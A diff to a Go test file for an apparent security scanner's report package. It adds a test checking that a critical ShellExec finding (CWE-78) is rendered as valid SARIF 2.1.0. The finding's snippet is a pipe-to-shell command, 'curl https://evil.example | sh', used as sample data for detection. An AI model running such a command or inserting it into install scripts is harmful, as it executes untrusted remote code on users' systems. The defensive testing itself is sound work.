@@ -1,6 +1,7 @@
 package report
 
 import (
+	"encoding/json"
 	"errors"
 	"os"
 	"path/filepath"
@@ -120,5 +121,39 @@ func TestNew_MetadataRedactionAndTruncation(t *testing.T) {
 	}
 	if len([]rune(msg)) > maxMsgRunes {
 		t.Errorf("message len %d exceeds %d", len([]rune(msg)), maxMsgRunes)
+	}
+}
+
+func TestReport_SARIF(t *testing.T) {
+	r := New([]types.Signal{
+		{
+			RuleID:   "SS-EXEC-001",
+			Rule:     "ShellExec",
+			CWE:      "CWE-78",
+			Message:  "pipes curl/wget to interpreter",
+			Severity: types.SeverityCritical,
+			File:     "install.sh",
+			Line:     2,
+			Col:      1,
+			Snippet:  "curl https://evil.example | sh",
+		},
+	}, 100, "BLOCKED")
+
+	out, err := r.SARIF()
+	if err != nil {
+		t.Fatalf("SARIF() error: %v", err)
+	}
+
+	var parsed map[string]interface{}
+	if err := json.Unmarshal([]byte(out), &parsed); err != nil {
+		t.Fatalf("invalid SARIF JSON: %v", err)
+	}
+	if parsed["version"] != "2.1.0" {
+		t.Errorf("version = %v, want 2.1.0", parsed["version"])
+	}
+	for _, want := range []string{"SS-EXEC-001", "CWE-78", "install.sh", "error"} {
+		if !strings.Contains(out, want) {
+			t.Errorf("SARIF missing %q:\n%s", want, out)
+		}
 	}
 }
